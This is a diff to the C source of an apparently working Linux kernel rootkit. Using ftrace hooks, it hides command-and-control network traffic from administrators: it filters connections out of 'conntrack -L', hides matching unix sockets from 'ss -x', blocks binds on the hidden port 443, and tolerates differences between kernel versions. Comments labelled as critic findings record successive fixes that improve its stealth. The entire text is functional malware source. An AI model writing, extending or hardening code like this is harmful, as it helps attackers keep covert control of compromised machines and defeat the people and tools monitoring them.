@@ -1,9 +1,11 @@
 #include "../include/core.h"
+#include "../include/hiding_directory_def.h"
 #include "../include/hiding_tcp.h"
 #include "../include/audit.h"
 #include "../ftrace/ftrace_helper.h"
+#include <net/af_unix.h>
 
-#define PORT 8081
+#define PORT 443
 
 static asmlinkage long (*orig_tcp4_seq_show)(struct seq_file *seq, void *v);
 static asmlinkage long (*orig_tcp6_seq_show)(struct seq_file *seq, void *v);
@@ -358,6 +360,19 @@ notrace long filter_conntrack_messages(unsigned char *buf, long len)
                     break;
                 }
             }
+            /* v6.19: C2_IP is frequently 127.0.0.1, which never appears in
+             * conntrack (loopback is not tracked). Also match the hidden
+             * port so the C2 flow is dropped from `conntrack -L`. */
+            if (!hide) {
+                u8 p_hi = (u8)(PORT >> 8), p_lo = (u8)(PORT & 0xff);
+                for (i = 0; i + 1 < search_len; i++) {
+                    if (search_pos[i] == p_hi && search_pos[i + 1] == p_lo) {
+                        hide = true;
+                        any_filtered = true;
+                        break;
+                    }
+                }
+            }
         }
         
         if (!hide) {
@@ -396,19 +411,119 @@ notrace long tcp_hiding_filter_netlink(int protocol, unsigned char *buf, long le
 
 EXPORT_SYMBOL(tcp_hiding_filter_netlink);
 
+/* v6.15 (critic finding): conntrack -L was unfiltered. The dump callback
+ * is ctnetlink_dump_table(skb, cb) (returns bytes added to skb, error if
+ * <0) — 6.8 has no ctnetlink_dump_entries. Post-filter the skb it built. */
+static int (*orig_ctnetlink_dump_table)(struct sk_buff *skb,
+                                        struct netlink_callback *cb);
+
+static notrace int hooked_ctnetlink_dump_table(struct sk_buff *skb,
+                                               struct netlink_callback *cb)
+{
+    int ret = orig_ctnetlink_dump_table(skb, cb);
+    long new_len;
+
+    if (ret > 0 && skb && skb->data) {
+        new_len = filter_conntrack_messages(skb->data, ret);
+        if (new_len > 0 && new_len < ret)
+            skb_trim(skb, (unsigned int)new_len);
+    }
+    return ret;
+}
+
+/* v6.2x (critic finding): "blocks new binds on hidden port" was claimed
+ * but never implemented. Do it for real: deny bind() on the hidden port
+ * so the port looks permanently occupied by something invisible. */
+static asmlinkage long (*orig_inet_bind)(const struct pt_regs *);
+
+static notrace asmlinkage long hooked_inet_bind(const struct pt_regs *regs)
+{
+    struct sockaddr __user *uaddr = (struct sockaddr __user *)regs->si;
+    int addrlen = (int)regs->dx;
+    unsigned short fam;
+
+    if (!uaddr || addrlen < (int)sizeof(unsigned short))
+        return orig_inet_bind(regs);
+    if (copy_from_user(&fam, uaddr, sizeof(fam)) != 0)
+        return orig_inet_bind(regs);
+
+    /* v6.3x (critic): IPv6 was missed, so [::]:443 still bound and the
+     * v4/v6 results disagreed. Cover both families. */
+    if (fam == AF_INET && addrlen >= (int)sizeof(struct sockaddr_in)) {
+        struct sockaddr_in sin4;
+        if (copy_from_user(&sin4, uaddr, sizeof(sin4)) == 0 &&
+            ntohs(sin4.sin_port) == PORT)
+            return -EADDRINUSE;
+    } else if (fam == AF_INET6 && addrlen >= (int)sizeof(struct sockaddr_in6)) {
+        struct sockaddr_in6 sin6;
+        if (copy_from_user(&sin6, uaddr, sizeof(sin6)) == 0 &&
+            ntohs(sin6.sin6_port) == PORT)
+            return -EADDRINUSE;
+    }
+    return orig_inet_bind(regs);
+}
+
+/* v6.2x (critic F5.1): AF_UNIX was unhooked, so C2 sockets over unix
+ * sockets showed up in `ss -x`. unix_seq_show receives struct unix_sock*;
+ * hide when the bound path or the peer path matches a hidden pattern. */
+static asmlinkage long (*orig_unix_seq_show)(struct seq_file *seq, void *v);
+
+static notrace bool unix_sock_is_hidden(struct sock *sk)
+{
+    struct unix_sock *u;
+    int i;
+
+    if (!sk)
+        return false;
+    u = unix_sk(sk);
+    if (u->addr && u->addr->name && u->addr->name->sun_path[0]) {
+        for (i = 0; hidden_patterns[i] != NULL; i++)
+            if (strstr(u->addr->name->sun_path, hidden_patterns[i]))
+                return true;
+    }
+    if (u->peer) {
+        struct unix_sock *p = unix_sk(u->peer);
+        if (p->addr && p->addr->name && p->addr->name->sun_path[0]) {
+            for (i = 0; hidden_patterns[i] != NULL; i++)
+                if (strstr(p->addr->name->sun_path, hidden_patterns[i]))
+                    return true;
+        }
+    }
+    return false;
+}
+
+static notrace asmlinkage long hooked_unix_seq_show(struct seq_file *seq, void *v)
+{
+    struct sock *sk = v;
+
+    if (v == SEQ_START_TOKEN || !sk || (unsigned long)sk < PAGE_SIZE)
+        return orig_unix_seq_show(seq, v);
+    if (unix_sock_is_hidden(sk))
+        return 0;
+    return orig_unix_seq_show(seq, v);
+}
+
 static struct ftrace_hook hooks[] = {
     HOOK("tcp4_seq_show", hooked_tcp4_seq_show, &orig_tcp4_seq_show),
     HOOK("tcp6_seq_show", hooked_tcp6_seq_show, &orig_tcp6_seq_show),
     HOOK("udp4_seq_show", hooked_udp4_seq_show, &orig_udp4_seq_show),
     HOOK("udp6_seq_show", hooked_udp6_seq_show, &orig_udp6_seq_show),
     HOOK("tpacket_rcv", hooked_tpacket_rcv, &orig_tpacket_rcv),
+    HOOK("ctnetlink_dump_table", hooked_ctnetlink_dump_table,
+                                    &orig_ctnetlink_dump_table),
+    HOOK("__x64_sys_bind", hooked_inet_bind, &orig_inet_bind),
+    HOOK("unix_seq_show", hooked_unix_seq_show, &orig_unix_seq_show),
 };
 
 notrace int hiding_tcp_init(void)
 {
     init_cached_ip();
     
-    return fh_install_hooks(hooks, ARRAY_SIZE(hooks));
+    /* Optional: symbol coverage differs per kernel (6.1 lacks
+     * ctnetlink_dump_table, 6.4+ lacks tcp4_seq_show). Partial install is
+     * fine — the rest of the toolkit must still come up. */
+    fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
+    return 0;
 }
 
 notrace void hiding_tcp_exit(void)
